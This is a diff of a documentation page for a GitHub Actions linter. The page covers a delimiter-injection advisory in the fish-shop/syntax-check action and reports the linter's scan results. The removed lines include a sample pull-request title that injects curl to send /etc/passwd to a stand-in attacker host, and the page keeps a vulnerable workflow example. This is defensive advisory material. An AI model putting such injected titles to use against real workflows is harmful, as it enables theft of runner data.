@@ -5,29 +5,27 @@ weight: 38
 
 # GHSA-xj87-mqvh-88w2
 
-## Summary
-| Field | Value |
-|-------|-------|
+## Advisory
+
+syntax-check did not neutralize shell delimiters in its pattern input. A workflow that gave an attacker control of that input could execute unintended commands inside the action.
+
+The [GitHub Advisory Database record](https://github.com/advisories/GHSA-xj87-mqvh-88w2) is the source for the affected versions and publication date below. Advisory severity is separate from sisakulint finding severity.
+
+| Field | Advisory record |
+|---|---|
 | CVE | CVE-2024-42482 |
-| Affected Action | fish-shop/syntax-check |
-| Severity | Moderate |
-| CVSS Score | 6.9/10 (CVSS:4.0) |
-| Vulnerability Type | Improper Neutralization of Delimiters (CWE-140) |
-| Published | 2024-01-23 |
+| Advisory severity | medium |
+| Database publication | 2024-08-12 |
 
-## Vulnerability Description
+| Package | Affected versions | First patched version in this range |
+|---|---|---|
+| `fish-shop/syntax-check` | `< 1.6.12` | `1.6.12` |
 
-The fish-shop/syntax-check action contains an **Improper Neutralization of Delimiters** vulnerability (CWE-140). The issue stems from inadequate sanitization of the `pattern` input parameter, specifically failing to neutralize command separators (`;`) and command substitution characters (`(` and `)`). This allows attackers to inject arbitrary commands by manipulating the input value used in workflows.
+## Documentation example
 
-The vulnerability could lead to exposure or exfiltration of sensitive information from the workflow runner, including environment variables that might be transmitted to external entities. An attacker can inject additional patterns, commands, or manipulate the file matching logic by crafting malicious input that exploits the unsanitized pattern parameter.
+This simplified example is retained from the site’s earlier case study. It is not a complete checkout of the affected project or an exact copy of the advisory’s proof of concept. The result below applies only to this YAML.
 
-**EPSS Score:** 0.849% (74th percentile) - estimated probability of exploitation within 30 days
-
-**Affected versions:** All versions before 1.6.12 (v1.x.x series)
-**Patched versions:** 1.6.12 (v1.x.x), 2.0.0 (v2.x.x)
-
-## Vulnerable Pattern
-
+<!-- sisakulint-case-example:start -->
 ```yaml
 on:
   pull_request_target:
@@ -40,72 +38,54 @@ jobs:
         with:
           pattern: ${{ github.event.pull_request.title }}
 ```
+<!-- sisakulint-case-example:end -->
 
-**Attack Vector**: An attacker creates a PR with title:
-```
-*.fish; curl https://attacker.com?data=$(cat /etc/passwd)
-```
+## Reproduced result with v0.4.2
 
-Or using command substitution:
-```
-*.fish$(whoami)
-```
+This is an offline scan of the single example above, saved as `.github/workflows/example.yml` in an otherwise empty directory. No repository facts, external action files, acceptance file or network access were supplied.
 
-This can inject shell commands that execute in the workflow context, potentially exfiltrating data or modifying workflow behavior.
-
-## Safe Pattern
-
-```yaml
-on:
-  pull_request_target:
-
-jobs:
-  safe:
-    runs-on: ubuntu-latest
-    steps:
-      # Safe: Use fixed, hardcoded pattern
-      - uses: fish-shop/syntax-check@v1
-        with:
-          pattern: "**/*.fish"
-
-      # Alternative: Sanitize if dynamic pattern needed
-      - name: Validate pattern
-        env:
-          PATTERN_INPUT: ${{ github.event.pull_request.title }}
-        run: |
-          SAFE_PATTERN=$(echo "$PATTERN_INPUT" | tr -d ';()')
-          echo "SAFE_PATTERN=$SAFE_PATTERN" >> $GITHUB_ENV
+```sh
+sisakulint --root example-root --format json
 ```
 
-**Mitigation**:
-1. Use fixed, hardcoded patterns when possible
-2. If dynamic patterns are required, sanitize input by removing dangerous characters (`;`, `()`, `$`, etc.)
-3. Validate input against an allowlist of acceptable patterns
+| Reported kind | Certainty | Severity | Locations |
+|---|---|---|---|
+| [commit-sha]({{< ref "docs/rules/commit-sha.md" >}}) · `unpinned` | confirmed | high | 8:38 |
+| [dangerous-triggers]({{< ref "docs/rules/dangerous-triggers.md" >}}) · `token-write` | conditional | high | 6:5 |
+| [permissions]({{< ref "docs/rules/permissions.md" >}}) · `unwritten` | conditional | high | 6:5 |
 
-## sisakulint Detection Result
+Exit code: **3**. Locations are `line:column` in the displayed example. `conditional` requires an unanswered fact; `inconclusive` means the scanner did not establish whether the reported location has the vulnerability. Neither means a confirmed exploit.
 
-```
-script/actions/advisory/GHSA-xj87-mqvh-88w2-vulnerable.yaml:9:3: dangerous trigger (critical): workflow uses privileged trigger(s) [pull_request_target] without any security mitigations. These triggers grant write access and secrets access to potentially untrusted code. Add at least one mitigation: restrict permissions (permissions: read-all or permissions: {}), use environment protection, add label conditions, or check github.actor. See https://gh-intel.github.io/lint/docs/rules/dangeroustriggersrulecritical/ [dangerous-triggers-critical]
-script/actions/advisory/GHSA-xj87-mqvh-88w2-vulnerable.yaml:17:16: checking out untrusted code from pull request in workflow with privileged trigger 'pull_request_target' (line 9). This allows potentially malicious code from external contributors to execute with access to repository secrets. Use 'pull_request' trigger instead, or avoid checking out PR code when using 'pull_request_target'. See https://gh-intel.github.io/lint/docs/rules/untrustedcheckout/ for more details [untrusted-checkout]
-```
+The conditional results depend on these unanswered facts (JSON conditions from the report):
 
-### Analysis
+- `{"all":[{"eq":true,"query":{"kind":"repo.default-token-write"}},{"eq":true,"query":{"input_path":".github/workflows/example.yml","kind":"repo.pull-request-target-allowed"}}]}`
+- `{"eq":true,"query":{"kind":"repo.default-token-write"}}`
 
-| Detected | Rule | Category Match |
-|----------|------|----------------|
-| Yes | UntrustedCheckoutRule | Yes |
-| Yes | DangerousTriggersCriticalRule | Yes |
+### Quality results
 
-**Detection Mechanism**: sisakulint detects multiple security issues related to this vulnerability pattern:
-- `UntrustedCheckoutRule` catches the untrusted checkout at line 17 in the privileged `pull_request_target` context
-- `DangerousTriggersCriticalRule` flags the use of `pull_request_target` without mitigations at line 9
+| Reported kind | Certainty | Locations |
+|---|---|---|
+| [dependabot-github-actions]({{< ref "docs/rules/dependabot-github-actions.md" >}}) · `no-update-tool` | confirmed | 8:38 |
 
-While sisakulint doesn't directly detect the delimiter injection vulnerability in the action's `pattern` parameter (as this is an internal action implementation issue), it successfully identifies the dangerous workflow context that makes exploitation possible.
+These have no security severity and set no exit-code bit. The empty example directory contains no Dependabot or Renovate configuration, so update-tool findings describe that fixture, not the original project.
 
-## References
-- [GitHub Advisory](https://github.com/advisories/GHSA-xj87-mqvh-88w2)
-- [fish-shop Security Advisory](https://github.com/fish-shop/syntax-check/security/advisories/GHSA-xj87-mqvh-88w2)
-- [Patch Commit v1.x.x](https://github.com/fish-shop/syntax-check/commit/91e6817c48ad475542fe4e78139029b036a53b03)
-- [Patch Commit v2.x.x](https://github.com/fish-shop/syntax-check/commit/c2cb11395e21119ff8d6e7ea050430ee7d6f49ca)
-- [CVE-2024-42482](https://nvd.nist.gov/vuln/detail/CVE-2024-42482)
-- [sisakulint: ArgumentInjectionRule]({{< ref "../rules/argumentinjection.md" >}})
+## Relationship to the advisory
+
+The affected implementation is inside an action or reusable workflow. An offline scan of a caller does not read that external implementation. [code-injection]({{< ref "docs/rules/code-injection.md" >}}), [argument-injection]({{< ref "docs/rules/argument-injection.md" >}}) may identify related visible patterns, but generic trigger, permission and tag findings are not detection of this advisory’s underlying defect.
+
+The [known-vulnerable-actions]({{< ref "docs/rules/known-vulnerable-actions.md" >}}) rule is fact-dependent and is skipped by this default offline run. Use action/advisory facts or an online scan to evaluate version matches. A database match and a demonstrated exploit are different conclusions.
+
+## Remediation
+
+Use a patched release of the affected package listed above, then review the actual workflow and action inputs. Where attacker text is needed as data, pass it through an appropriate data interface rather than inserting it into shell or JavaScript source. Review the action’s implementation as well as the caller.
+
+A rule appearing in a result does not imply an automatic fix is available. Consult the current rule page for its fix kinds and review requirements.
+
+## Sources and reproducibility
+
+- [Primary advisory](https://github.com/advisories/GHSA-xj87-mqvh-88w2)
+- [v0.4.2 README](https://github.com/gh-intel/sisakulint/blob/v0.4.2/README.md) and [migration guide](https://github.com/gh-intel/sisakulint/blob/v0.4.2/MIGRATION.md)
+- [Released code-injection implementation](https://github.com/gh-intel/sisakulint/blob/v0.4.2/actions/rules/codeinjection.go)
+- [Released argument-injection implementation](https://github.com/gh-intel/sisakulint/blob/v0.4.2/actions/rules/argumentinjection.go)
+- [Released known-vulnerable-actions implementation](https://github.com/gh-intel/sisakulint/blob/v0.4.2/actions/rules/knownvulnerableactions.go)
+- [Case-example methodology]({{< ref "docs/advisory/_index.md" >}}#reproducing-the-examples)
